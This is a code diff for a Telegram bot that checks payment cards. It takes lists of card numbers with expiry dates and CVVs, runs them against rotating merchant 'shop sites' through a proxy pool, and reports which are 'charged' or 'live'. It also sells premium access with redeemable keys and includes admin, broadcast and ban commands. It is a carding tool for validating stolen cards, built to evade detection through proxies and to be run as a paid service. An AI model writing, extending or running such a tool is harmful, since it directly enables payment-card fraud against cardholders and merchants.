-        return await update.message.reply_text(f"❌ no valid proxies (bad `{bad}`)", parse_mode=ParseMode.MARKDOWN)
-    await update.message.reply_text(f"🔍 probing `{len(valid_raw)}` proxies…", parse_mode=ParseMode.MARKDOWN)
-    live, dead = await probe_proxies(valid_raw)
-    added = dup = 0
-    for p in live:
-        if await g_proxy_add(p):
-            added += 1
-        else:
-            dup += 1
-    total = await g_proxies()
-    await update.message.reply_text(
-        f"📊 *Proxy add result*\n\n"
-        f"✅ live `{len(live)}` · ❌ dead `{len(dead)}` · ➖ bad `{bad}`\n"
-        f"📥 added `{added}` · dup `{dup}`\n"
-        f"🌐 global proxies: `{len(total)}`",
-        parse_mode=ParseMode.MARKDOWN)
-
-
-@_owner_only
-async def cmd_myproxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    lst = await g_proxies()
-    if not lst:
-        return await update.message.reply_text("no global proxies")
-    body = "\n".join(f"`{i+1}.` `{p}`" for i, p in enumerate(lst[:100]))
-    more = f"\n… `{len(lst)-100}` more" if len(lst) > 100 else ""
-    await update.message.reply_text(f"🌐 *Global proxies ({len(lst)}):*\n{body}{more}", parse_mode=ParseMode.MARKDOWN)
-
-
-@_owner_only
-async def cmd_clearpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    await g_proxies_clear()
-    await update.message.reply_text("🗑 global proxies cleared")
-
-
-@_owner_only
-async def cmd_health(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    msg = await update.message.reply_text(f"🔍 probing `{len(APIS)}` APIs…", parse_mode=ParseMode.MARKDOWN)
-    live_apis, dead_apis = await probe_apis()
-    proxies = await g_proxies()
-    live_proxies, dead_proxies = await probe_proxies(proxies) if proxies else ([], [])
-    lines = [
-        f"🏥 *Health Check*",
-        f"",
-        f"⚙️ *APIs:* ✅ `{len(live_apis)}` · ❌ `{len(dead_apis)}`",
-    ]
-    if dead_apis:
-        lines.append("\n*Dead APIs:*")
-        for a in dead_apis[:10]:
-            lines.append(f"• `{a}`")
-        if len(dead_apis) > 10:
-            lines.append(f"… +`{len(dead_apis)-10}` more")
-    lines.append(f"\n🌐 *Proxies:* ✅ `{len(live_proxies)}` · ❌ `{len(dead_proxies)}`")
-    try:
-        await msg.edit_text("\n".join(lines), parse_mode=ParseMode.MARKDOWN)
-    except Exception:
-        await update.message.reply_text("\n".join(lines), parse_mode=ParseMode.MARKDOWN)
-
-
-@_owner_only
-async def cmd_admin(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    nsites = len(await g_sites())
-    nproxies = len(await g_proxies())
-    text = (
-        f"👑 *Admin Panel*\n\n"
-        f"🌐 sites: `{nsites}`\n"
-        f"🌐 proxies: `{nproxies}`\n"
-        f"⚙️ APIs: `{len(APIS)}`\n\n"
-        f"Tap below 👇"
-    )
-    kb = InlineKeyboardMarkup([
-        [InlineKeyboardButton("🌐 Sites", callback_data="adm_sites"),
-         InlineKeyboardButton("🌐 Proxies", callback_data="adm_proxies")],
-        [InlineKeyboardButton("🏥 Health", callback_data="adm_health"),
-         InlineKeyboardButton("📊 Active Jobs", callback_data="adm_monitor")],
-        [InlineKeyboardButton("🔑 Gen Keys", callback_data="adm_genkey_hint"),
-         InlineKeyboardButton("📢 Broadcast", callback_data="adm_broadcast_hint")],
-        [InlineKeyboardButton("👤 User Info", callback_data="adm_userinfo_hint"),
-         InlineKeyboardButton("🎁 Give Plan", callback_data="adm_giveplan_hint")],
+# ─── /start ───────────────────────────────────────────────────────────────────
+async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    uname = update.effective_user.username or str(uid)
+    db_upsert_user(uid, uname)
+    plan  = db_plan_label(uid)
+    is_admin = uid in ADMIN_IDS
+    kb = []
+    if is_admin:
+        kb.append([InlineKeyboardButton("👑 Admin Panel", callback_data="admin_panel")])
+    kb.append([
+        InlineKeyboardButton("📊 Status", callback_data="cb_status"),
+        InlineKeyboardButton("🔗 Sites",  callback_data="cb_sites"),
     ])
-    await update.message.reply_text(text, parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
-
-
-@_owner_only
-async def cmd_genkey(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if len(ctx.args) < 4:
-        return await update.message.reply_text(
-            "usage: `/genkey premium <days> <qty> <max_dev>`", parse_mode=ParseMode.MARKDOWN)
-    try:
-        plan, days, qty, max_dev = ctx.args[0].lower(), int(ctx.args[1]), int(ctx.args[2]), int(ctx.args[3])
-    except ValueError:
-        return await update.message.reply_text("❌ bad numbers")
-    if plan != "premium" or qty < 1 or qty > 50:
-        return await update.message.reply_text("plan=premium, qty 1-50")
-    keys = await db_key_create(plan, days, max_dev, qty, update.effective_user.id)
-    key_lines = "\n".join(f"{i+1}. `{k}`" for i, k in enumerate(keys))
-    text = (
-        f"📢 OFFICIAL BROADCAST 📢\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"*🔑 MULTI-DEVICE KEYS GENERATED ✅*\n"
-        f"━━━━━━━━━━━━━━━━━\n"
-        f"👑 *Plan:* {plan.title()} Access\n"
-        f"📅 *Duration:* {days} Days\n"
-        f"👥 *Max Users Per Key:* {max_dev}\n"
-        f"📊 *Quantity:* {qty}\n"
-        f"━━━━━━━━━━━━━━━━━\n{key_lines}\n━━━━━━━━━━━━━━━━━\n"
-        f"💡 *Redeem:* `/redeem KEY`\n"
-        f"🤖 *Bot:* {BOT_USERNAME}\n\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"🤖 Bot: {BOT_USERNAME}\n"
-        f"👑 Admin: [Click here]({OWNER_LINK})\n"
-        f"━━━━━━━━━━━━━━━━━━━━━━━━━━"
-    )
-    await update.message.reply_text(text, parse_mode=ParseMode.MARKDOWN, disable_web_page_preview=True)
-
-
-@_owner_only
-async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if not ctx.args:
-        return await update.message.reply_text("usage: `/broadcast <text>`", parse_mode=ParseMode.MARKDOWN)
-    text = " ".join(ctx.args)
-    uids = await db_all_user_ids()
-    sent = failed = 0
-    msg = await update.message.reply_text(f"📢 broadcasting to {len(uids)}…")
-    for u in uids:
-        try:
-            await ctx.bot.send_message(u, text, parse_mode=ParseMode.MARKDOWN)
-            sent += 1
-            await asyncio.sleep(0.05)
-        except Exception:
-            failed += 1
-    await msg.edit_text(f"✅ `{sent}` · ❌ `{failed}`", parse_mode=ParseMode.MARKDOWN)
-
-
-@_owner_only
-async def cmd_userinfo(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if not ctx.args:
-        return await update.message.reply_text("usage: `/userinfo <uid>`", parse_mode=ParseMode.MARKDOWN)
-    try:
-        uid = int(ctx.args[0])
-    except ValueError:
-        return await update.message.reply_text("bad uid")
-    u = await db_user_get(uid)
-    if not u:
-        return await update.message.reply_text("not found")
-    s = await db_stats_get(uid)
-    exp_s = datetime.fromtimestamp(u.get("plan_expires") or 0, IST).strftime("%d %b %Y") if u.get("plan_expires") else "—"
+    kb.append([InlineKeyboardButton("ℹ️ Help", callback_data="cb_help")])
     await update.message.reply_text(
-        f"👤 *User* `{uid}`\n@{u.get('username','—')}\n"
-        f"Plan {_plan_badge(u.get('plan','free'))} · Expires `{exp_s}`\n\n"
-        f"Checked `{s['checked']}` · Charged `{s['charged']}` · Live `{s['live']}` · "
-        f"Dead `{s['dead']}` · Err `{s['errors']}` · APIErr `{s['api_errors']}`",
-        parse_mode=ParseMode.MARKDOWN)
+        f"⚡ <b>Welcome to {BOT_NAME}</b> ⚡\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"👤 User: @{uname}  [{plan}]\n\n"
+        f"<b>Commands:</b>\n"
+        f"/chk — check cards (reply .txt or inline)\n"
+        f"/addsite — add shop site (admin)\n"
+        f"/sites — list sites\n"
+        f"/redeem KEY — activate plan\n"
+        f"/status — bot stats\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"🤖 {BOT_NAME}  |  👑 {OWNER_NAME}",
+        parse_mode=ParseMode.HTML,
+        reply_markup=InlineKeyboardMarkup(kb),
+    )
 
-
-@_owner_only
-async def cmd_giveplan(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if len(ctx.args) < 2:
-        return await update.message.reply_text("usage: `/giveplan <uid> <days>`", parse_mode=ParseMode.MARKDOWN)
-    try:
-        uid, days = int(ctx.args[0]), int(ctx.args[1])
-    except ValueError:
-        return await update.message.reply_text("bad numbers")
-    async with aiosqlite.connect(DB_PATH) as db:
-        exp = int(time.time()) + days * 86400
-        await db.execute(
-            "INSERT INTO users (user_id, plan, plan_expires, first_seen, last_seen) VALUES (?,?,?,?,?) "
-            "ON CONFLICT(user_id) DO UPDATE SET plan='premium', plan_expires=excluded.plan_expires",
-            (uid, "premium", exp, int(time.time()), int(time.time())))
-        await db.commit()
-    await update.message.reply_text(f"✅ {uid} → premium {days}d")
-
-
-@_owner_only
-async def cmd_revoke(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+# ─── /redeem ──────────────────────────────────────────────────────────────────
+async def cmd_redeem(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    uname = update.effective_user.username or str(uid)
+    db_upsert_user(uid, uname)
     if not ctx.args:
-        return await update.message.reply_text("usage: `/revoke KEY`", parse_mode=ParseMode.MARKDOWN)
-    async with aiosqlite.connect(DB_PATH) as db:
-        await db.execute("UPDATE keys SET revoked=1 WHERE key=?", (ctx.args[0],))
-        await db.commit()
-    await update.message.reply_text("✅ revoked")
+        await update.message.reply_text("Usage: /redeem KEY"); return
+    key = ctx.args[0].strip().upper()
+    row = db_redeem_key(key, uid)
+    if not row:
+        await update.message.reply_text("❌ Invalid or already used key."); return
+    db_set_plan(uid, row["plan"], row["days"])
+    await update.message.reply_text(
+        f"✅ <b>Key Redeemed!</b>\n"
+        f"Plan: <b>{row['plan'].title()}</b>  •  {row['days']} days\n"
+        f"Key: <code>{key}</code>",
+        parse_mode=ParseMode.HTML,
+    )
 
+# ─── /addsite (admin only) ────────────────────────────────────────────────────
+@admin_only
+async def cmd_addsite(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    added = []
+    if ctx.args:
+        for a in ctx.args:
+            url = a.strip().rstrip("/")
+            if not url.startswith("http"):
+                url = "https://" + url
+            if db_add_site(url, uid):
+                added.append(url)
+    elif update.message.reply_to_message and update.message.reply_to_message.document:
+        doc  = update.message.reply_to_message.document
+        file = await ctx.bot.get_file(doc.file_id)
+        raw  = bytearray()
+        async with aiohttp.ClientSession() as s:
+            async with s.get(file.file_path) as r:
+                raw = await r.read()
+        for line in raw.decode("utf-8", errors="ignore").splitlines():
+            url = line.strip().rstrip("/")
+            if not url:
+                continue
+            if not url.startswith("http"):
+                url = "https://" + url
+            if db_add_site(url, uid):
+                added.append(url)
+    if not added:
+        await update.message.reply_text("No new sites added."); return
+    _rebuild_site_cycle()
+    txt = "\n".join(f"✅ <code>{u}</code>" for u in added)
+    await update.message.reply_text(f"<b>Added {len(added)} site(s):</b>\n{txt}", parse_mode=ParseMode.HTML)
 
-@_owner_only
-async def cmd_monitor(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    active = [u for u, r in running.items() if r]
-    if not active:
-        return await update.message.reply_text("📊 no active jobs")
-    body = "\n".join(f"• `{u}` — running" for u in active)
-    await update.message.reply_text(f"📊 *Active ({len(active)}):*\n{body}", parse_mode=ParseMode.MARKDOWN)
+# ─── /sites ───────────────────────────────────────────────────────────────────
+@guard
+async def cmd_sites(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    sites = db_all_sites()
+    if not sites:
+        await update.message.reply_text("No sites. Admin: /addsite"); return
+    txt = "\n".join(f"{i+1}. <code>{s}</code>" for i, s in enumerate(sites[:30]))
+    more = f"\n…+{len(sites)-30} more" if len(sites) > 30 else ""
+    await update.message.reply_text(
+        f"🔗 <b>Sites ({len(sites)}) — pool: {len(_site_pool)}</b>\n{txt}{more}",
+        parse_mode=ParseMode.HTML,
+    )
 
+# ─── /delsite (admin) ─────────────────────────────────────────────────────────
+@admin_only
+async def cmd_delsite(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not ctx.args:
+        await update.message.reply_text("Usage: /delsite URL"); return
+    db_del_site(ctx.args[0].strip())
+    _rebuild_site_cycle()
+    await update.message.reply_text("✅ Deleted.")
 
-# ─────────────── callbacks ───────────────
-async def on_callback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    await q.answer()
-    d = q.data
+# ─── /addpxy (ADMIN ONLY — user does not add proxy) ───────────────────────────
+@admin_only
+async def cmd_addpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    added = []
 
-    # public
-    if d == "buy":
-        return await q.message.reply_text(f"💎 Contact owner: {OWNER_LINK}", disable_web_page_preview=True)
-    if d == "stats":
-        s = await db_stats_get(q.from_user.id)
-        return await q.message.reply_text(
-            f"Checked `{s['checked']}` · Charged `{s['charged']}` · Live `{s['live']}` · Dead `{s['dead']}`",
-            parse_mode=ParseMode.MARKDOWN)
+    # all proxy formats supported
+    async def _load(text: str):
+        for line in text.splitlines():
+            p = normalise_proxy(line)
+            if not p:
+                continue
+            if db_add_proxy(p, uid):
+                added.append(p)
 
-    # admin-only below
-    if not _is_owner(q.from_user.id):
+    if ctx.args:
+        await _load(" ".join(ctx.args).replace(",", "\n"))
+    elif update.message.reply_to_message:
+        rm = update.message.reply_to_message
+        if rm.document:
+            file = await ctx.bot.get_file(rm.document.file_id)
+            async with aiohttp.ClientSession() as s:
+                async with s.get(file.file_path) as r:
+                    raw = await r.read()
+            await _load(raw.decode("utf-8", errors="ignore"))
+        elif rm.text:
+            await _load(rm.text)
+
+    if not added:
+        await update.message.reply_text(
+            "No new proxies added.\n"
+            "Supported formats:\n"
+            "  host:port\n"
+            "  host:port:user:pass\n"
+            "  user:pass@host:port\n"
+            "  http://...  socks5://..."
+        ); return
+    await update.message.reply_text(f"✅ Added {len(added)} proxy/proxies.")
+
+# ─── /delpxy (admin) ──────────────────────────────────────────────────────────
+@admin_only
+async def cmd_delpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    if not ctx.args:
+        await update.message.reply_text("Usage: /delpxy PROXY"); return
+    db_del_proxy(ctx.args[0].strip())
+    await update.message.reply_text("✅ Proxy deleted.")
+
+# ─── /proxies (admin) ─────────────────────────────────────────────────────────
+@admin_only
+async def cmd_proxies(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    px = db_proxies()
+    if not px:
+        await update.message.reply_text("No proxies. Admin: /addpxy"); return
+    txt = "\n".join(f"<code>{p}</code>" for p in px[:30])
+    await update.message.reply_text(
+        f"🌐 <b>Proxies ({len(px)})</b>\n{txt}" + ("\n…more" if len(px) > 30 else ""),
+        parse_mode=ParseMode.HTML,
+    )
+
+# ─── /chk — with inline proxy choice ─────────────────────────────────────────
+@guard
+async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    uid   = update.effective_user.id
+    uname = update.effective_user.username or str(uid)
+    msg   = update.message
+
+    # check if another chk is already running for this user
+    ulock = _get_user_lock(uid)
+    if ulock.locked():
+        await msg.reply_text("⏳ Your previous check is still running. Wait for it to finish.")
         return
 
-    if d == "adm_sites":
-        lst = await g_sites()
-        body = "\n".join(f"`{i+1}.` `{s}`" for i, s in enumerate(lst[:50])) or "—"
-        kb = InlineKeyboardMarkup([[
-            InlineKeyboardButton("➕ Add", callback_data="adm_addsites_hint"),
-            InlineKeyboardButton("🗑 Clear", callback_data="adm_clearsites"),
-            InlineKeyboardButton("🔙", callback_data="adm_back"),
-        ]])
-        await q.message.reply_text(f"🌐 *Sites ({len(lst)}):*\n{body}", parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
-    elif d == "adm_addsites_hint":
-        await q.message.reply_text("`/addsites domain.com` or reply .txt with /addsites", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_clearsites":
-        await g_sites_clear()
-        await q.message.reply_text("🗑 sites cleared")
-    elif d == "adm_proxies":
-        lst = await g_proxies()
-        body = "\n".join(f"`{i+1}.` `{p}`" for i, p in enumerate(lst[:50])) or "—"
-        kb = InlineKeyboardMarkup([[
-            InlineKeyboardButton("➕ Add", callback_data="adm_addpxy_hint"),
-            InlineKeyboardButton("🗑 Clear", callback_data="adm_clearpxy"),
-            InlineKeyboardButton("🔙", callback_data="adm_back"),
-        ]])
-        await q.message.reply_text(f"🌐 *Proxies ({len(lst)}):*\n{body}", parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
-    elif d == "adm_addpxy_hint":
-        await q.message.reply_text("`/addpxy host:port` or reply .txt with /addpxy", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_clearpxy":
-        await g_proxies_clear()
-        await q.message.reply_text("🗑 proxies cleared")
-    elif d == "adm_health":
-        live_apis, dead_apis = await probe_apis()
-        proxies = await g_proxies()
-        live_proxies, dead_proxies = await probe_proxies(proxies) if proxies else ([], [])
-        await q.message.reply_text(
-            f"🏥 *Health*\n"
-            f"⚙️ APIs: ✅ `{len(live_apis)}` · ❌ `{len(dead_apis)}`\n"
-            f"🌐 Proxies: ✅ `{len(live_proxies)}` · ❌ `{len(dead_proxies)}`",
-            parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_monitor":
-        active = [u for u, r in running.items() if r]
-        if not active:
-            await q.message.reply_text("📊 no active jobs")
-        else:
-            body = "\n".join(f"• `{u}` — running" for u in active)
-            await q.message.reply_text(f"📊 *Active ({len(active)}):*\n{body}", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_genkey_hint":
-        await q.message.reply_text("`/genkey premium <days> <qty> <max_dev>`", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_broadcast_hint":
-        await q.message.reply_text("`/broadcast <text>`", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_userinfo_hint":
-        await q.message.reply_text("`/userinfo <uid>`", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_giveplan_hint":
-        await q.message.reply_text("`/giveplan <uid> <days>`", parse_mode=ParseMode.MARKDOWN)
-    elif d == "adm_back":
-        await cmd_admin_from_cb(q)
+    cards: list[str] = []
+    site: str  = ""
+    proxy: str = ""
 
+    # --- parse input ----------------------------------------------------------
+    if msg.reply_to_message and msg.reply_to_message.document:
+        doc  = msg.reply_to_message.document
+        file = await ctx.bot.get_file(doc.file_id)
+        async with aiohttp.ClientSession() as s:
+            async with s.get(file.file_path) as r:
+                raw = await r.read()
+        cards = parse_cards_from_text(raw.decode("utf-8", errors="ignore"))
+        for a in (ctx.args or []):
+            a = a.strip()
+            if re.match(r"^https?://", a):
+                if not site: site = a
+            elif a and not proxy:
+                proxy = normalise_proxy(a)
+    elif msg.reply_to_message and msg.reply_to_message.text:
+        cards = parse_cards_from_text(msg.reply_to_message.text)
+        for a in (ctx.args or []):
+            a = a.strip()
+            if re.match(r"^https?://", a):
+                if not site: site = a
+    else:
+        args = ctx.args or []
+        if args:
+            c = parse_card(args[0])
+            if c:
+                cards = [c]
+                for a in args[1:]:
+                    if re.match(r"^https?://", a):
+                        if not site: site = a
+                    elif a and not proxy:
+                        proxy = normalise_proxy(a)
 
-async def cmd_admin_from_cb(q):
-    nsites = len(await g_sites())
-    nproxies = len(await g_proxies())
-    text = (
-        f"👑 *Admin Panel*\n\n"
-        f"🌐 sites: `{nsites}`\n"
-        f"🌐 proxies: `{nproxies}`\n"
-        f"⚙️ APIs: `{len(APIS)}`\n\n"
-        f"Tap below 👇"
-    )
-    kb = InlineKeyboardMarkup([
-        [InlineKeyboardButton("🌐 Sites", callback_data="adm_sites"),
-         InlineKeyboardButton("🌐 Proxies", callback_data="adm_proxies")],
-        [InlineKeyboardButton("🏥 Health", callback_data="adm_health"),
-         InlineKeyboardButton("📊 Active Jobs", callback_data="adm_monitor")],
-        [InlineKeyboardButton("🔑 Gen Keys", callback_data="adm_genkey_hint"),
-         InlineKeyboardButton("📢 Broadcast", callback_data="adm_broadcast_hint")],
-        [InlineKeyboardButton("👤 User Info", callback_data="adm_userinfo_hint"),
-         InlineKeyboardButton("🎁 Give Plan", callback_data="adm_giveplan_hint")],
-    ])
-    await q.message.reply_text(text, parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
+    if not cards:
+        await msg.reply_text(
+            "Usage:\n"
+            "  /chk cc|mm|yy|cvv [site] [proxy]\n"
+            "  /chk  (reply to .txt with cards)\n"
+            "  /chk  (reply to text block)",
+        ); return
 
+    if not site:
+        site = await next_site()
+        if not site:
+            await msg.reply_text("❌ No site configured. Contact admin."); return
 
-# ─────────────── boot ───────────────
-async def _on_startup(app):
-    await db_init()
-    _client_get()
-    print(f"{BOT_NAME} v5 up · {len(APIS)} APIs · x{BATCH_CONCURRENCY} parallel · paced")
+    # store pending check in context for callback
+    ctx.user_data["pending_cards"] = cards
+    ctx.user_data["pending_site"]  = site
+    ctx.user_data["pending_proxy"] = proxy   # may be empty
 
+    has_proxies = bool(db_proxies()) or bool(proxy)
 
-async def _on_shutdown(app):
-    global _client
-    if _client and not _client.is_closed:
-        await _client.aclose()
-
-
-def main():
-    if not BOT_TOKEN:
-        raise SystemExit("BOT_TOKEN missing")
-    app = (
-        Application.builder()
-        .token(BOT_TOKEN)
-        .post_init(_on_startup)
-        .post_shutdown(_on_shutdown)
-        .build()
-    )
-    handlers = [
-        ("start", cmd_start),
-        ("chk", cmd_chk), ("stop", cmd_stop),
-        ("stats", cmd_stats), ("redeem", cmd_redeem), ("buy", cmd_buy),
-        ("admin", cmd_admin), ("monitor", cmd_monitor), ("health", cmd_health),
-        ("addsites", cmd_addsites), ("mysites", cmd_mysites), ("clearsites", cmd_clearsites),
-        ("addpxy", cmd_addpxy), ("myproxy", cmd_myproxy), ("clearpxy", cmd_clearpxy),
-        ("genkey", cmd_genkey), ("broadcast", cmd_broadcast),
-        ("userinfo", cmd_userinfo), ("giveplan", cmd_giveplan), ("revoke", cmd_revoke),
+    kb = [
+        [InlineKeyboardButton("✅ Check with Proxy",    callback_data="chk_with_proxy")],
+        [InlineKeyboardButton("🚫 Check without Proxy", callback_data="chk_no_proxy")],
     ]
-    for name, fn in handlers:
-        app.add_handler(CommandHandler(name, fn))
-    app.add_handler(CallbackQueryHandler(on_callback))
-    app.run_polling(allowed_updates=Update.ALL_TYPES)
+    if not has_proxies:
+        kb = [[InlineKeyboardButton("🚫 Check without Proxy", callback_data="chk_no_proxy")]]
 
+    await msg.reply_text(
+        f"💳 <b>{len(cards)} card(s)</b> ready.\nChoose check mode:",
+        parse_mode=ParseMode.HTML,
+        reply_markup=InlineKeyboardMarkup(kb),
+    )
+
+# ─── CALLBACK HANDLER ─────────────────────────────────────────────────────────
+async def handle_callback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    q   = update.callback_query
+    uid = q.from_user.id
+    uname = q.from_user.username or str(uid)
+    await q.answer()
+
+    data = q.data
+
+    # ── Admin panel ───────────────────────────────────────────────────────────
+    if data == "admin_panel":
+        if uid not in ADMIN_IDS:
+            await q.edit_message_text("🚫 Not admin."); return
+        kb = [
+            [InlineKeyboardButton("👥 Users",      callback_data="admin_users"),
+             InlineKeyboardButton("🔑 Keys",       callback_data="admin_keys")],
+            [InlineKeyboardButton("🌐 Proxies",    callback_data="admin_proxies"),
+             InlineKeyboardButton("🔗 Sites",      callback_data="admin_sites")],
+            [InlineKeyboardButton("📊 Stats",      callback_data="admin_stats"),
+             InlineKeyboardButton("📢 Broadcast",  callback_data="admin_bc_info")],
+            [InlineKeyboardButton("➕ Add User",   callback_data="admin_adduser_info"),
+             InlineKeyboardButton("🔨 Ban",        callback_data="admin_ban_info")],
+            [InlineKeyboardButton("🔑 Gen Key",    callback_data="admin_genkey_info")],
+            [InlineKeyboardButton("« Back",        callback_data="admin_back")],
+        ]
+        await q.edit_message_text(
+            f"👑 <b>Admin Panel</b> — {BOT_NAME}\n━━━━━━━━━━━━━━━\nSelect action:",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup(kb),
+        )
+        return
+
+    if data == "admin_back":
+        kb = [
+            [InlineKeyboardButton("👑 Admin Panel", callback_data="admin_panel")],
+            [InlineKeyboardButton("📊 Status", callback_data="cb_status"),
+             InlineKeyboardButton("🔗 Sites",  callback_data="cb_sites")],
+        ]
+        await q.edit_message_text(
+            f"⚡ <b>{BOT_NAME}</b> — Main Menu",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup(kb),
+        )
+        return
+
+    if data == "admin_users":
+        if uid not in ADMIN_IDS: return
+        with db_conn() as c:
+            rows = c.execute("SELECT uid,username,plan,expires FROM users ORDER BY created DESC LIMIT 20").fetchall()
+        now = int(time.time())
+        lines = []
+        for r in rows:
+            exp = ""
+            if r["expires"]:
+                rem = r["expires"] - now
+                exp = f" ({rem//86400}d left)" if rem > 0 else " (expired)"
+            lines.append(f"<code>{r['uid']}</code> @{r['username']} [{r['plan']}{exp}]")
+        txt = "\n".join(lines) if lines else "None"
+        await q.edit_message_text(f"👥 <b>Users</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
+
+    if data == "admin_keys":
+        if uid not in ADMIN_IDS: return
+        with db_conn() as c:
+            rows = c.execute("SELECT * FROM keys ORDER BY created DESC LIMIT 20").fetchall()
+        lines = [f"<code>{r['key']}</code>  {r['plan']} {r['days']}d  [{r['used']}/{r['max_users']}]" for r in rows]
+        txt = "\n".join(lines) if lines else "None"
+        await q.edit_message_text(f"🔑 <b>Keys</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
+
+    if data == "admin_proxies":
+        if uid not in ADMIN_IDS: return
+        px = db_proxies()
+        txt = "\n".join(f"<code>{p}</code>" for p in px[:20]) if px else "None"
+        await q.edit_message_text(f"🌐 <b>Proxies ({len(px)})</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
+
+    if data == "admin_sites":
+        if uid not in ADMIN_IDS: return
+        sites = db_all_sites()
+        txt = "\n".join(f"{i+1}. <code>{s}</code>" for i, s in enumerate(sites[:20])) if sites else "None"
+        await q.edit_message_text(f"🔗 <b>Sites ({len(sites)})</b>\n{txt}", parse_mode=ParseMode.HTML,
+                                  reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]))
+        return
+
+    if data == "admin_stats":
+        if uid not in ADMIN_IDS: return
+        with db_conn() as c:
+            total_users   = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+            prem_users    = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?", (int(time.time()),)).fetchone()[0]
+            total_sites   = c.execute("SELECT COUNT(*) FROM sites").fetchone()[0]
+            total_proxies = c.execute("SELECT COUNT(*) FROM proxies").fetchone()[0]
+            total_keys    = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
+        await q.edit_message_text(
+            f"📊 <b>Stats</b>\n"
+            f"Users: {total_users}  Premium: {prem_users}\n"
+            f"Sites: {total_sites}  Proxies: {total_proxies}\n"
+            f"Keys: {total_keys}  APIs: {len(APIS)}",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_bc_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "📢 <b>Broadcast</b>\nReply to any message with /broadcast",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_adduser_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "➕ <b>Add User</b>\n/adduser [uid] [plan] [days]\nExample: /adduser 123456 premium 30",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_ban_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "🔨 <b>Ban User</b>\n/ban [uid]",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    if data == "admin_genkey_info":
+        if uid not in ADMIN_IDS: return
+        await q.edit_message_text(
+            "🔑 <b>Generate Key</b>\n/genkey [plan] [days] [max_users] [qty]\nExample: /genkey premium 30 1 5",
+            parse_mode=ParseMode.HTML,
+            reply_markup=InlineKeyboardMarkup([[InlineKeyboardButton("« Back", callback_data="admin_panel")]]),
+        )
+        return
+
+    # ── inline status / sites ─────────────────────────────────────────────────
+    if data == "cb_status":
+        with db_conn() as c:
+            total_users   = c.execute("SELECT COUNT(*) FROM users").fetchone()[0]
+            prem_users    = c.execute("SELECT COUNT(*) FROM users WHERE plan='premium' AND expires>?", (int(time.time()),)).fetchone()[0]
+            total_sites   = c.execute("SELECT COUNT(*) FROM sites").fetchone()[0]
+            total_proxies = c.execute("SELECT COUNT(*) FROM proxies").fetchone()[0]
+            total_keys    = c.execute("SELECT COUNT(*) FROM keys").fetchone()[0]
+        await q.edit_message_text(
+            f"📊 <b>Bot Status</b>\n"
+            f"━━━━━━━━━━━━━━━━━━━━\n"
